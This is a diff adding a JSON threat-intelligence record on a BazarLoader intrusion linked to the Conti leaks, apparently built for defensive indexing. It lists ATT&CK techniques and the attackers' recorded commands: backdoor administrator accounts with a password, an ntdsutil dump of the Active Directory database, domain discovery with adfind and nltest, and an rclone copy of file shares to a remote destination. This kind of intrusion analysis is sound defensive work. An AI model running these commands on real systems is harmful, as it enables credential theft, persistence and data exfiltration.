@@ -1,0 +1,242 @@
+{
+ "id": "2021-10-04-dfir-report-bazarloader-and-the-conti-leaks",
+ "source": "dfir-report",
+ "sourceName": "The DFIR Report",
+ "title": "BazarLoader and the Conti Leaks",
+ "url": "https://thedfirreport.com/2021/10/04/bazarloader-and-the-conti-leaks/",
+ "published": "2021-10-04",
+ "summary": "Intro In July, we observed an intrusion that started from a BazarLoader infection and lasted approximately three days. The threat actor’s main priority was to map the domain network, while looking for interesting data to exfiltrate. Their preferred method of operation was through GUI applications such as RDP and AnyDesk. Historically, BazarLoader was used to […]",
+ "techniques": [
+  "T1036.004",
+  "T1566",
+  "T1566.001",
+  "T1078.002",
+  "T1059",
+  "T1204",
+  "T1059.001",
+  "T1059.003",
+  "T1204.002",
+  "T1136",
+  "T1078",
+  "T1087.001",
+  "T1055",
+  "T1055.012",
+  "T1218",
+  "T1218.011",
+  "T1003",
+  "T1003.001",
+  "T1003.005",
+  "T1482",
+  "T1087",
+  "T1083",
+  "T1057",
+  "T1135",
+  "T1018",
+  "T1518",
+  "T1033",
+  "T1124",
+  "T1570",
+  "T1021",
+  "T1021.001",
+  "T1021.002",
+  "T1021.006",
+  "T1005",
+  "T1039",
+  "T1074",
+  "T1074.001",
+  "T1074.002"
+ ],
+ "cves": [],
+ "queries": [
+  {
+   "language": "YARA",
+   "title": "Yara",
+   "tables": []
+  }
+ ],
+ "artifacts": [
+  {
+   "kind": "command",
+   "platform": "windows",
+   "raw": "net user sqlbackup qc69t4b#z0ke3 /add",
+   "program": "net.exe",
+   "section": "Persistence"
+  },
+  {
+   "kind": "command",
+   "platform": "windows",
+   "raw": "net user localadmin qc69t4b#z0ke3 /add",
+   "program": "net.exe",
+   "section": "Persistence"
+  },
+  {
+   "kind": "command",
+   "platform": "windows",
+   "raw": "net localgroup administrators localadmin /add",
+   "program": "net.exe",
+   "section": "Persistence"
+  },
+  {
+   "kind": "file",
+   "platform": "windows",
+   "raw": "C:\\Winows\\System32\\SearchIndexer.exe",
+   "section": "Credential Access"
+  },
+  {
+   "kind": "file",
+   "platform": "windows",
+   "raw": "C:\\Windows\\system32\\lsass.exe",
+   "section": "Credential Access"
+  },
+  {
+   "kind": "file",
+   "platform": "windows",
+   "raw": "C:\\Windows\\SYSTEM32\\ntdll.dll",
+   "section": "Credential Access"
+  },
+  {
+   "kind": "file",
+   "platform": "windows",
+   "raw": "C:\\Windows\\System32\\KERNELBASE.dll",
+   "section": "Credential Access"
+  },
+  {
+   "kind": "command",
+   "platform": "windows",
+   "raw": "ntdsutil \"ac in ntds\" \"ifm\" \"create full c:\\windows\\temp\\crashpad\\x\" q q",
+   "program": "ntdsutil.exe",
+   "section": "Credential Access"
+  },
+  {
+   "kind": "command",
+   "platform": "windows",
+   "raw": "net view /all /domain",
+   "program": "net.exe",
+   "section": "Discovery"
+  },
+  {
+   "kind": "command",
+   "platform": "windows",
+   "raw": "nltest /domain_trusts /all_trusts",
+   "program": "nltest.exe",
+   "section": "Discovery"
+  },
+  {
+   "kind": "command",
+   "platform": "windows",
+   "raw": "net localgroup \"administrator\" (comment: command mistyped)",
+   "program": "net.exe",
+   "section": "Discovery"
+  },
+  {
+   "kind": "command",
+   "platform": "windows",
+   "raw": "nltest /dclist",
+   "program": "nltest.exe",
+   "section": "Discovery"
+  },
+  {
+   "kind": "command",
+   "platform": "windows",
+   "raw": "net localgroup Administrateurs (comment: French translation of the named group administrators)",
+   "program": "net.exe",
+   "section": "Discovery"
+  },
+  {
+   "kind": "command",
+   "platform": "windows",
+   "raw": "adfind.exe -f \"(objectcategory=person)\"",
+   "program": "adfind.exe",
+   "section": "Discovery"
+  },
+  {
+   "kind": "command",
+   "platform": "windows",
+   "raw": "adfind.exe -f \"objectcategory=computer\"",
+   "program": "adfind.exe",
+   "section": "Discovery"
+  },
+  {
+   "kind": "command",
+   "platform": "windows",
+   "raw": "adfind.exe -f \"(objectcategory=organizationalunit)\"",
+   "program": "adfind.exe",
+   "section": "Discovery"
+  },
+  {
+   "kind": "command",
+   "platform": "windows",
+   "raw": "adfind.exe -sc trustdmp",
+   "program": "adfind.exe",
+   "section": "Discovery"
+  },
+  {
+   "kind": "command",
+   "platform": "windows",
+   "raw": "adfind.exe -subnets -f (objectcategory=subnet)",
+   "program": "adfind.exe",
+   "section": "Discovery"
+  },
+  {
+   "kind": "command",
+   "platform": "windows",
+   "raw": "adfind.exe -f \"(objectcategory=group)\"",
+   "program": "adfind.exe",
+   "section": "Discovery"
+  },
+  {
+   "kind": "command",
+   "platform": "windows",
+   "raw": "adfind.exe -gcb -sc trustdmp",
+   "program": "adfind.exe",
+   "section": "Discovery"
+  },
+  {
+   "kind": "command",
+   "platform": "windows",
+   "raw": "net group \"domain admins\" /domain",
+   "program": "net.exe",
+   "section": "Discovery"
+  },
+  {
+   "kind": "command",
+   "platform": "windows",
+   "raw": "net view \"Domain Controller name\"",
+   "program": "net.exe",
+   "section": "Discovery"
+  },
+  {
+   "kind": "command",
+   "platform": "windows",
+   "raw": "net view \"Second Domain Controller name\"",
+   "program": "net.exe",
+   "section": "Discovery"
+  },
+  {
+   "kind": "script",
+   "platform": "windows",
+   "raw": "\"Command\": \"Invoke-ShareFinder -CheckShareAccess -Verbose | Out-File -Encoding ascii C:\\ProgramData\\shares.txt\"",
+   "section": "Discovery"
+  },
+  {
+   "kind": "script",
+   "platform": "windows",
+   "raw": "Get-ADDomainController -Filter * | ft",
+   "section": "Discovery"
+  },
+  {
+   "kind": "script",
+   "platform": "windows",
+   "raw": "Get-ADComputer -Filter * -Properties * | Get-Member",
+   "section": "Discovery"
+  },
+  {
+   "kind": "command",
+   "platform": "windows",
+   "raw": "rclone.exe copy--max-age 3y \"\\\\<redacted>\\C$\\Shares\" remote: <redacted>\\<redacted> --bwlimit 2M -q --ignore-existing --auto-confirm --multi-thread-streams 12 --transfers 12 -P",
+   "program": "rclone.exe",
+   "truncated": true,
+   "section": "Exfiltration"
+  }
+ ]
+}
